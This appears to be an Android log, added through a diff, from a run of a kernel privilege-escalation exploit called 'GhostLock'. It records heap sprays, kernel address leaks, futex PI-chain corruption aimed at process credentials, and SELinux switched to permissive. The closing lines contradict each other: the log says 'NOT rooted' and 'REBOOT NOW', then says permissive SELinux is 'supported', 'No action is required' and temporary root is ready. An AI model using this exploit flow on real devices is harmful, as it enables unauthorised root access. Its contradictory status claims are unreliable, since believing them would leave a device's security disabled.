+10-06 22:37:17.097 I/GhostLock( 5205): GL| [*]   pi_tree    = {pc=ffffff8002b7cab8 right=0 left=ffffff804eab9998} -> 0x...7c4 *(target)=value  [upstream shape]
+10-06 22:37:17.099 I/GhostLock( 5205): GL| [*]   store bytes: b8 ca b7 (enforcing/checkreqprot/initialized)
+10-06 22:37:17.101 I/GhostLock( 5205): GL| [*] [mov] memfd stream armed: 512 pages (2048 KiB) in one write
+10-06 22:37:17.212 I/GhostLock( 5205): GL| [*] [churn] 247 vmstat-pages/s memfree=107540 kB memavail=697124 kB
+10-06 22:37:17.333 I/GhostLock( 5205): GL| [*] [slab] whole prepare: mm 1040->1004 (-36) slabs 77->74 (-3)
+10-06 22:37:17.334 I/GhostLock( 5205): GL| [*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=8) pool(held=1040 seed=0 rel_pairs=40) mov_pages=512 mov_us=7250
+10-06 22:37:17.334 I/GhostLock( 5205): GL| [*] [spray] payload ready +4009ms
+10-06 22:37:17.694 I/GhostLock( 5205): GL| [*] prepare_kernel_page ok attempt=1 +4432ms
+10-06 22:37:17.695 I/GhostLock( 5205): GL| [*] [T+30225ms]   heap spray done
+10-06 22:37:17.815 I/GhostLock( 5205): GL| [*] witness[W2: cred]: page=ffffff802b0b4000 pfn=6b0b4 flags=0000000000008000 slab=0 buddy=0 chead=1 -> HIT
+10-06 22:37:17.816 I/GhostLock( 5205): GL| [*] witness[W2: cred]:   pagetype unreadable (worker could not parse /proc/pagetypeinfo)
+10-06 22:37:17.817 I/GhostLock( 5205): GL| [*] owner pool exhausted (walk_seq=6 of 7) -- rebuilding so this walk gets untouched owners
+10-06 22:37:18.055 I/GhostLock( 5205): GL| [*] perf task: 0xffffff804a4be000 (932/1024 votes, 14 candidates near init_task discarded)
+10-06 22:37:18.298 I/GhostLock( 5205): GL| [*] perf task: 0xffffff80671c6c00 (871/1024 votes, 15 candidates near init_task discarded)
+10-06 22:37:18.539 I/GhostLock( 5205): GL| [*] perf task: 0xffffff805a0d2400 (878/1024 votes, 19 candidates near init_task discarded)
+10-06 22:37:18.781 I/GhostLock( 5205): GL| [*] perf task: 0xffffff8055543280 (66/1024 votes, 941 candidates near init_task discarded)
+10-06 22:37:19.144 I/GhostLock( 5205): GL| [*] perf task: 0xffffff8055543280 (30/1024 votes, 980 candidates near init_task discarded)
+10-06 22:37:19.386 I/GhostLock( 5205): GL| [*] perf task: 0xffffff8055543280 (57/1024 votes, 948 candidates near init_task discarded)
+10-06 22:37:19.388 I/GhostLock( 5205): GL| [*] owner pool: 7 tasks
+10-06 22:37:19.391 I/GhostLock( 5205): GL| [*]   owner[0]=0xffffff804a4be000
+10-06 22:37:19.393 I/GhostLock( 5205): GL| [*]   owner[1]=0xffffff80671c6c00
+10-06 22:37:19.394 I/GhostLock( 5205): GL| [*]   owner[2]=0xffffff805a0d2400
+10-06 22:37:19.397 I/GhostLock( 5205): GL| [*]   owner[3]=0xffffff8055543280
+10-06 22:37:19.399 I/GhostLock( 5205): GL| [*]   owner[4]=0xffffff8055543280
+10-06 22:37:19.403 I/GhostLock( 5205): GL| [*]   owner[5]=0xffffff8055543280
+10-06 22:37:19.405 I/GhostLock( 5205): GL| [*]   owner[6]=0xffffff8065711200
+10-06 22:37:19.406 I/GhostLock( 5205): GL| [*] owner thread tid=16494 cpu=0
+10-06 22:37:19.408 I/GhostLock( 5205): GL| [*] consumer thread tid=16495 cpu=1 (target=1)
+10-06 22:37:19.410 I/GhostLock( 5205): GL| [*] waiter thread tid=16493 cpu=0
+10-06 22:37:19.411 I/GhostLock( 5205): GL| [*] waiter futex armed tid=16493 cpu=0 wait_sec=1
+10-06 22:37:19.414 I/GhostLock( 5205): GL| [*] main requeue target waiter_tid=16493 self=5349 cpu=0
+10-06 22:37:19.415 I/GhostLock( 5205): GL| [*] main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+10-06 22:37:19.417 I/GhostLock( 5205): GL| [+]   [ckpt] enforce=0 -- write LANDED before the join
+10-06 22:37:19.418 I/GhostLock( 5205): GL| [*] waiter futex done tid=16493 cpu=0 ret=-1 errno=11 sigusr1=3
+10-06 22:37:19.420 I/GhostLock( 5205): GL| [*] mcast route enter walk#3 self=16493 cpu=0 waiter_tid=16493 page=ffffff802b0b4000 lock=ffffff802b0b4e80 task=ffffff802b0b5280 target=ffffff804eab9998 value=0000000000000000 off=96 attempts=3 probe=0
+10-06 22:37:19.421 I/GhostLock( 5205): GL| [*] mcast shape=B tri=0 pc=ffffff8002b7cab8 right=0000000000000000 left=ffffff804eab9998 lock=ffffff802b0b4e80 task=ffffff802b0b5280
+10-06 22:37:19.422 I/GhostLock( 5205): GL| [*] mcast route seq=1 walk#3 lock=ffffff802b0b4e80 prev_ret=0 prev_errno=0 calls=0 success=0 self=16493 cpu=0
+10-06 22:37:19.423 I/GhostLock( 5205): GL| [*] consumer FIRE seq=1 tid=16493 self=16495 cpu=1 calls_this=0
+10-06 22:37:19.424 I/GhostLock( 5205): GL| [*] consumer seq=1 setattr done tid=16493 nice=1 ret=0 errno=0 self=16495 cpu=1 stamp_ret=-1 stamp_errno=99
+10-06 22:37:19.425 I/GhostLock( 5205): GL| [*] mcast route won seq=1 walk#3 lock=ffffff802b0b4e80
+10-06 22:37:19.426 I/GhostLock( 5205): GL| [*] mcast route done=1 calls=1 success=1 step=0 errno=0
+10-06 22:37:19.427 I/GhostLock( 5205): GL| [*] owner holding f_pi_target, chained on f_pi_chain ret=0 errno=0 cpu=0
+10-06 22:37:19.428 I/GhostLock( 5205): GL| [*]   [ckpt] route_done step=0 err=0 calls=1 success=1
+10-06 22:37:20.364 I/GhostLock( 5205): GL| [*] [T+32923ms]   PI route done
+10-06 22:37:20.365 I/GhostLock( 5205): GL| [-]   self uid=2000 euid=2000 (post-route)
+10-06 22:37:23.620 I/GhostLock( 5205): GL| [-] W2 uid probe: no answer within 3s (expected whenever the child already went into the payload) -- falling back to the store's own result
+10-06 22:37:23.621 I/GhostLock( 5205): GL| [*] W2: cred attempt 4/5
+10-06 22:37:26.637 I/GhostLock( 5205): GL| [-] W2 uid probe: no answer within 3s (expected whenever the child already went into the payload) -- falling back to the store's own result
+10-06 22:37:26.638 I/GhostLock( 5205): GL| [*] === W2: cred === target=0xffffff804eab9998 mode=2 leaf=0
+10-06 22:37:26.639 I/GhostLock( 5205): GL| [*] [T+39168ms]   heap spray start
+10-06 22:37:26.758 I/GhostLock( 5205): GL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-06 22:37:26.759 I/GhostLock( 5205): GL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-06 22:37:27.846 I/GhostLock( 5205): GL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +1126ms
+10-06 22:37:29.051 I/GhostLock( 5205): GL| [*] [spray] finding futex collisions... +2383ms
+10-06 22:37:30.016 I/GhostLock( 5205): GL| [*] [spray] early collision screen 16/7 at 31%
+10-06 22:37:30.620 I/GhostLock( 5205): GL| [*] [spray] futex collisions found +3981ms
+10-06 22:37:30.622 I/GhostLock( 5205): GL| [*] [spray] mm_struct leaked=0xffffff8043798c00 +3990ms
+10-06 22:37:30.623 I/GhostLock( 5205): GL| [*] [spray] leaked=ffffff8043798c00 slab_base=ffffff8043798000 frag_order=2
+10-06 22:37:30.624 I/GhostLock( 5205): GL| [*] payload waiter@ffffff8043799180 compact=1 child=1 value=ffffff8002b7cab8 target=ffffff804eab9998
+10-06 22:37:30.625 I/GhostLock( 5205): GL| [*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+10-06 22:37:30.626 I/GhostLock( 5205): GL| [*]   pi_tree    = {pc=ffffff8002b7cab8 right=0 left=ffffff804eab9998} -> 0x...7c4 *(target)=value  [upstream shape]
+10-06 22:37:30.628 I/GhostLock( 5205): GL| [*]   store bytes: b8 ca b7 (enforcing/checkreqprot/initialized)
+10-06 22:37:30.629 I/GhostLock( 5205): GL| [*] [mov] memfd stream armed: 512 pages (2048 KiB) in one write
+10-06 22:37:30.742 I/GhostLock( 5205): GL| [*] [churn] 203 vmstat-pages/s memfree=131768 kB memavail=687228 kB
+10-06 22:37:30.863 I/GhostLock( 5205): GL| [*] [slab] whole prepare: mm 1044->1012 (-32) slabs 72->70 (-2)
+10-06 22:37:30.864 I/GhostLock( 5205): GL| [*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=8) pool(held=1040 seed=0 rel_pairs=40) mov_pages=512 mov_us=7374
+10-06 22:37:30.866 I/GhostLock( 5205): GL| [*] [spray] payload ready +4175ms
+10-06 22:37:31.468 I/GhostLock( 5205): GL| [*] prepare_kernel_page ok attempt=1 +4784ms
+10-06 22:37:31.470 I/GhostLock( 5205): GL| [*] [T+43958ms]   heap spray done
+10-06 22:37:31.471 I/GhostLock( 5205): GL| [*] witness[W2: cred]: page=ffffff8043798000 pfn=83798 flags=0000000000000400 slab=0 buddy=1 chead=0 -> MISS(buddy)
+10-06 22:37:31.473 I/GhostLock( 5205): GL| [*] witness[W2: cred]:   window -4:0400 -3:0400 -2:0400 -1:082c +0:0400 +1:0400 +2:0400 +3:0400 +4:0868 +5:0400 +6:582c (block=4 pages; neighbours are compound heads too)
+10-06 22:37:31.474 I/GhostLock( 5205): GL| [*] witness[W2: cred]:   pagetype unreadable (worker could not parse /proc/pagetypeinfo)
+10-06 22:37:31.476 I/GhostLock( 5205): GL| [-] witness[W2: cred]: page ffffff8043798000 is NOT ours -- REFUSING to ignite on it (retry_write_stage will respray)
+10-06 22:37:31.478 I/GhostLock( 5205): GL| [-] W2: cred attempt 4 route failed; backing off
+10-06 22:37:31.590 I/GhostLock( 5205): GL| [*] W2: cred attempt 5/5
+10-06 22:37:34.613 I/GhostLock( 5205): GL| [-] W2 uid probe: no answer within 3s (expected whenever the child already went into the payload) -- falling back to the store's own result
+10-06 22:37:34.614 I/GhostLock( 5205): GL| [*] === W2: cred === target=0xffffff804eab9998 mode=2 leaf=0
+10-06 22:37:34.615 I/GhostLock( 5205): GL| [*] [T+47087ms]   heap spray start
+10-06 22:37:34.617 I/GhostLock( 5205): GL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-06 22:37:34.618 I/GhostLock( 5205): GL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-06 22:37:35.941 I/GhostLock( 5205): GL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +1296ms
+10-06 22:37:37.146 I/GhostLock( 5205): GL| [*] [spray] finding futex collisions... +2596ms
+10-06 22:37:38.110 I/GhostLock( 5205): GL| [*] [spray] early collision screen 12/7 at 31%
+10-06 22:37:38.715 I/GhostLock( 5205): GL| [*] [spray] futex collisions found +4179ms
+10-06 22:37:38.840 I/GhostLock( 5205): GL| [*] [spray] mm_struct leaked=0xffffff805be24800 +4235ms
+10-06 22:37:38.842 I/GhostLock( 5205): GL| [*] [spray] leaked=ffffff805be24800 slab_base=ffffff805be24000 frag_order=2
+10-06 22:37:38.844 I/GhostLock( 5205): GL| [*] payload waiter@ffffff805be25180 compact=1 child=1 value=ffffff8002b7cab8 target=ffffff804eab9998
+10-06 22:37:38.846 I/GhostLock( 5205): GL| [*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+10-06 22:37:38.849 I/GhostLock( 5205): GL| [*]   pi_tree    = {pc=ffffff8002b7cab8 right=0 left=ffffff804eab9998} -> 0x...7c4 *(target)=value  [upstream shape]
+10-06 22:37:38.850 I/GhostLock( 5205): GL| [*]   store bytes: b8 ca b7 (enforcing/checkreqprot/initialized)
+10-06 22:37:38.852 I/GhostLock( 5205): GL| [*] [mov] memfd stream armed: 512 pages (2048 KiB) in one write
+10-06 22:37:38.960 I/GhostLock( 5205): GL| [*] [churn] 129 vmstat-pages/s memfree=142448 kB memavail=679208 kB
+10-06 22:37:38.967 I/GhostLock( 5205): GL| [*] [slab] whole prepare: mm 1044->1012 (-32) slabs 69->67 (-2)
+10-06 22:37:38.968 I/GhostLock( 5205): GL| [*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=8) pool(held=1040 seed=0 rel_pairs=40) mov_pages=512 mov_us=7317
+10-06 22:37:38.969 I/GhostLock( 5205): GL| [*] [spray] payload ready +4416ms
+10-06 22:37:39.683 I/GhostLock( 5205): GL| [*] prepare_kernel_page ok attempt=1 +5072ms
+10-06 22:37:39.684 I/GhostLock( 5205): GL| [*] [T+52168ms]   heap spray done
+10-06 22:37:39.686 I/GhostLock( 5205): GL| [*] witness[W2: cred]: page=ffffff805be24000 pfn=9be24 flags=0000000000000400 slab=0 buddy=1 chead=0 -> MISS(buddy)
+10-06 22:37:39.687 I/GhostLock( 5205): GL| [*] witness[W2: cred]:   window -4:0800 -3:0800 -2:086c -1:0800 +0:0400 +1:0400 +2:0400 +3:0400 +4:082c +5:0800 +6:0800 (block=4 pages; neighbours are compound heads too)
+10-06 22:37:39.689 I/GhostLock( 5205): GL| [*] witness[W2: cred]:   pagetype unreadable (worker could not parse /proc/pagetypeinfo)
+10-06 22:37:39.691 I/GhostLock( 5205): GL| [-] witness[W2: cred]: page ffffff805be24000 is NOT ours -- REFUSING to ignite on it (retry_write_stage will respray)
+10-06 22:37:39.692 I/GhostLock( 5205): GL| [-] W2: cred attempt 5 route failed; backing off
+10-06 22:37:42.825 I/GhostLock( 5205): GL| [-] W2 uid probe: no answer within 3s (expected whenever the child already went into the payload) -- falling back to the store's own result
+10-06 22:37:43.066 I/GhostLock( 5205): GL| [*] perf task: 0xffffff80579db600 (798/1024 votes, 4 candidates near init_task discarded)
+10-06 22:37:43.308 I/GhostLock( 5205): GL| [*] perf task: 0xffffff80579d9200 (856/1024 votes, 29 candidates near init_task discarded)
+10-06 22:37:43.549 I/GhostLock( 5205): GL| [*] perf task: 0xffffff80579dec00 (829/1024 votes, 14 candidates near init_task discarded)
+10-06 22:37:43.790 I/GhostLock( 5205): GL| [*] perf task: 0xffffff80579dda00 (882/1024 votes, 8 candidates near init_task discarded)
+10-06 22:37:44.154 I/GhostLock( 5205): GL| [*] perf task: 0xffffff80579dc800 (859/1024 votes, 15 candidates near init_task discarded)
+10-06 22:37:44.396 I/GhostLock( 5205): GL| [*] perf task: 0xffffff80579da400 (872/1024 votes, 9 candidates near init_task discarded)
+10-06 22:37:44.397 I/GhostLock( 5205): GL| [*] owner pool: 7 tasks
+10-06 22:37:44.398 I/GhostLock( 5205): GL| [*]   owner[0]=0xffffff80579db600
+10-06 22:37:44.399 I/GhostLock( 5205): GL| [*]   owner[1]=0xffffff80579d9200
+10-06 22:37:44.400 I/GhostLock( 5205): GL| [*]   owner[2]=0xffffff80579dec00
+10-06 22:37:44.401 I/GhostLock( 5205): GL| [*]   owner[3]=0xffffff80579dda00
+10-06 22:37:44.402 I/GhostLock( 5205): GL| [*]   owner[4]=0xffffff80579dc800
+10-06 22:37:44.403 I/GhostLock( 5205): GL| [*]   owner[5]=0xffffff80579da400
+10-06 22:37:44.405 I/GhostLock( 5205): GL| [*]   owner[6]=0xffffff8065711200
+10-06 22:37:44.407 I/GhostLock( 5205): GL| [*] W2b: repairing init_cred+8 (the cred swap's collateral)
+10-06 22:37:44.409 I/GhostLock( 5205): GL| [*] W2b: repair init_cred+8 attempt 1/5
+10-06 22:37:45.122 I/GhostLock( 5205): GL| [*] === W2b: repair init_cred+8 === target=0xffffff8002b7cac0 mode=1 leaf=1
+10-06 22:37:45.123 I/GhostLock( 5205): GL| [*] [T+57631ms]   heap spray start
+10-06 22:37:45.242 I/GhostLock( 5205): GL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-06 22:37:45.243 I/GhostLock( 5205): GL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-06 22:37:45.485 I/GhostLock( 5205): GL| [-] cred pair never closed (cred=0 real=2000) -- refusing to commit credentials (that would BUG kernel/cred.c:459)
+10-06 22:37:46.573 I/GhostLock( 5205): GL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +1402ms
+10-06 22:37:48.022 I/GhostLock( 5205): GL| [*] [spray] finding futex collisions... +2895ms
+10-06 22:37:48.865 I/GhostLock( 5205): GL| [*] [spray] early collision screen 16/7 at 31%
+10-06 22:37:49.711 I/GhostLock( 5205): GL| [*] [spray] futex collisions found +4504ms
+10-06 22:37:49.712 I/GhostLock( 5205): GL| [*] [spray] mm_struct leaked=0xffffff8051a9a000 +4541ms
+10-06 22:37:49.713 I/GhostLock( 5205): GL| [*] [spray] leaked=ffffff8051a9a000 slab_base=ffffff8051a98000 frag_order=2
+10-06 22:37:49.715 I/GhostLock( 5205): GL| [*] payload waiter@ffffff8051a99180 compact=1 child=0 value=0000000000000000 target=ffffff8002b7cac0
+10-06 22:37:49.716 I/GhostLock( 5205): GL| [*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+10-06 22:37:49.718 I/GhostLock( 5205): GL| [*]   pi_tree    = {pc=ffffff8002b7cab8 right=0000000000000000 left=0000000000000000} -> 0x...798 *(target)=value  [perongh shape]
+10-06 22:37:49.719 I/GhostLock( 5205): GL| [*] [mov] memfd stream armed: 512 pages (2048 KiB) in one write
+10-06 22:37:49.831 I/GhostLock( 5205): GL| [*] [churn] 355 vmstat-pages/s memfree=160408 kB memavail=675004 kB
+10-06 22:37:49.953 I/GhostLock( 5205): GL| [*] [slab] whole prepare: mm 1032->1000 (-32) slabs 66->64 (-2)
+10-06 22:37:49.954 I/GhostLock( 5205): GL| [*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=8) pool(held=1040 seed=0 rel_pairs=40) mov_pages=512 mov_us=6177
+10-06 22:37:49.955 I/GhostLock( 5205): GL| [*] [spray] payload ready +4721ms
+10-06 22:37:50.681 I/GhostLock( 5205): GL| [*] prepare_kernel_page ok attempt=1 +5494ms
+10-06 22:37:50.682 I/GhostLock( 5205): GL| [*] [T+63178ms]   heap spray done
+10-06 22:37:50.683 I/GhostLock( 5205): GL| [*] witness[W2b: repair init_cred+8]: page=ffffff8051a98000 pfn=91a98 flags=0000000000000400 slab=0 buddy=1 chead=0 -> MISS(buddy)
+10-06 22:37:50.684 I/GhostLock( 5205): GL| [*] witness[W2b: repair init_cred+8]:   window -4:0400 -3:0868 -2:086c -1:0268 +0:0400 +1:0400 +2:0400 +3:0400 +4:5828 +5:0868 +6:002c (block=4 pages; neighbours are compound heads too)
+10-06 22:37:50.685 I/GhostLock( 5205): GL| [*] witness[W2b: repair init_cred+8]:   pagetype unreadable (worker could not parse /proc/pagetypeinfo)
+10-06 22:37:50.686 I/GhostLock( 5205): GL| [-] witness[W2b: repair init_cred+8]: page ffffff8051a98000 is NOT ours -- REFUSING to ignite on it (retry_write_stage will respray)
+10-06 22:37:50.687 I/GhostLock( 5205): GL| [-] W2b: repair init_cred+8 attempt 1 route failed; backing off
+10-06 22:37:50.801 I/GhostLock( 5205): GL| [*] W2b: repair init_cred+8 attempt 2/5
+10-06 22:37:50.803 I/GhostLock( 5205): GL| [*] W2b repair routed=0
+10-06 22:37:50.809 I/GhostLock( 5205): GL| [-] W2 verify got no answer (the child is already inside the payload, so it no longer services the uid pipe) but the cred store DID land (routed=1) -- running the second shot anyway: closing the pair is the only thing that lets that child commit credentials
+10-06 22:37:50.813 I/GhostLock( 5205): GL| [*] W2 witness: beacon lead_uid=2000 lead_seccomp=0 -- NOT rooted
+10-06 22:37:50.814 I/GhostLock( 5205): GL| [+] W2: chain alive -- witness=0 route_cred=1 route_real=0 (route flags only; independent read did NOT confirm -- treat with suspicion)
+10-06 22:37:50.815 I/GhostLock( 5205): GL| [-] ORACLE child exit: exited=1 code=3 signalled=0 sig=0
+10-06 22:37:53.710 I/GhostLock( 5205): GL| [-] restore agent: 60 s timeout, still permissive -- restoring SELinux
+10-06 22:38:05.938 I/GhostLock( 5205): GL| [-] SELinux restore through root FAILED (enforce=0 checkreqprot=1) -- REBOOT NOW (leaving it permissive kills system_server then zygote)
+10-06 22:38:08.719 I/GhostLock( 5205): GL| [-] SELinux restore through root FAILED (enforce=0 checkreqprot=1) -- REBOOT NOW (leaving it permissive kills system_server then zygote)
+10-06 22:39:07.034 I/GhostLock( 5205): GL| gl: file channel: no answer for nonce 1791297485.5349 (payload running?)
+10-06 22:39:11.996 I/GhostLock( 5205): GL| [-] NO root channel reachable (file channel rc=5, socket unreachable); withdrawing /data/local/tmp/su and /data/local/tmp/glroot.info so no unusable `su` is left behind
+10-06 22:39:11.997 I/GhostLock( 5205): GL| [+] no app seccomp filter (adb/shell flow); skipping W3
+10-06 22:39:14.051 I/GhostLock( 5205): GL| [*] [T+146534ms] exploit complete
+10-06 22:40:07.526 I/GhostLock( 5205): GL| [-] SELinux left permissive (enforce=0).  Per this kernel/build that is a supported state and the exploit's writes still land.  No action is required.
+10-06 22:40:07.529 I/GhostLock( 5205): GL| [-] temporary root ready; root manager handoff pending
+10-06 22:40:07.750 I/GhostLock( 5205): GL| <b> payload exited code=0
+10-06 22:40:07.755 I/GhostLock( 5205): GL| <b> finished rc=0
